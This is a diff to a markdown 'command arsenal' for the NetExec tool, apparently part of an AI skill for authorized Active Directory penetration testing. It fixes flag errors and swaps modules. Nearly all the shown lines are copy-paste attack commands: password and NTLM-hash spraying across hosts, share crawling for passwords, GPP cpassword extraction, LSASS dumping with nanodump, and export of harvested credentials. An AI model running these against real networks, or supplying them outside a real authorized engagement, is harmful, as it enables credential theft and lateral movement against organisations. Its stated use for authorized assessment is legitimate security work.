@@ -1,6 +1,6 @@
 # NetExec (nxc) Command Arsenal — `godmode-netexec`
 
-Exhaustive, copy-paste command set for authorized internal/AD assessment. `SKILL.md` carries the methodology; this file is the long tail. Organized by protocol and by action (auth → enum → spray → dump → exec → modules). Replace `10.0.0.0/24`, `dc01`, `corp.local`, `user`, `pass`, `<NTLM>`. `nxc` and `netexec` are the same binary (successor to CrackMapExec).
+Full copy-paste command set for authorized internal/AD assessment. `SKILL.md` carries the methodology; this file is the long tail. Organized by protocol and by action (auth → enum → spray → dump → exec → modules). Replace `10.0.0.0/24`, `dc01`, `corp.local`, `user`, `pass`, `<NTLM>`. `nxc` and `netexec` are the same binary (successor to CrackMapExec).
 
 Legend: `(Pwn3d!)` = local admin on that host; **high-signal** = loud/EDR-visible.
 
@@ -79,8 +79,8 @@ nxc ldap dc01 -u u -p pw --query '(servicePrincipalName=*)' 'sAMAccountName serv
 nxc smb dc01 -u validuser -p pw --pass-pol
 # 2) one password across many users, then WAIT the observation window (never many pw per user)
 nxc smb dc01 -u users.txt -p 'Autumn2026!' --continue-on-success
-# 3) password == username
-nxc smb dc01 -u users.txt -u-as-p --no-bruteforce
+# 3) password == username (same file to -u and -p; NetExec has no -u-as-p flag)
+nxc smb dc01 -u users.txt -p users.txt --no-bruteforce --continue-on-success  # --no-bruteforce: single host, not a range
 # 4) hash spray across hosts (reuse of a local admin hash)
 nxc smb 10.0.0.0/24 -u administrator -H <NTLM> --local-auth --continue-on-success
 # 5) Kerberos pre-auth spray (quieter than SMB on some setups)
@@ -127,7 +127,7 @@ nxc smb 10.0.0.0/24 -u u -p pw -M spider_plus                  # crawl all share
 nxc smb 10.0.0.10 -u u -p pw -M spider_plus -o READ_ONLY=false # also test write
 nxc smb 10.0.0.10 -u u -p pw --spider C$ --pattern pass        # grep share for 'pass'
 nxc smb dc01 -u u -p pw -M gpp_password -M gpp_autologin        # SYSVOL GPP cpassword / autologin
-nxc smb 10.0.0.0/24 -u u -p pw -M handlekatz -M procdump        # alt credential-file grabs
+nxc smb 10.0.0.10 -u u -p pw -M nanodump                        # LSASS dump (SMB LSASS modules: lsassy, nanodump, mimikatz[deprecated])
 ```
 
 ---
@@ -170,8 +170,8 @@ nxc smb 10.0.0.10 -u u -p pw -M <module> -o KEY=value
 ```bash
 nxc smb 10.0.0.0/24 -u u -p pw --log run.log                   # save output
 nxcdb                                                           # interactive workspace DB (hosts/creds/shares)
-# nxc stores valid creds in its DB; later runs can reuse them automatically within a workspace
-nxc -u u -p pw --export-creds                                   # export discovered creds
+# nxc auto-stores valid creds in its workspace DB; browse/export from the nxcdb shell
+# (NetExec has no --export-creds flag) — e.g. inside nxcdb:  creds   /   export creds detailed
 ```
 
 ---
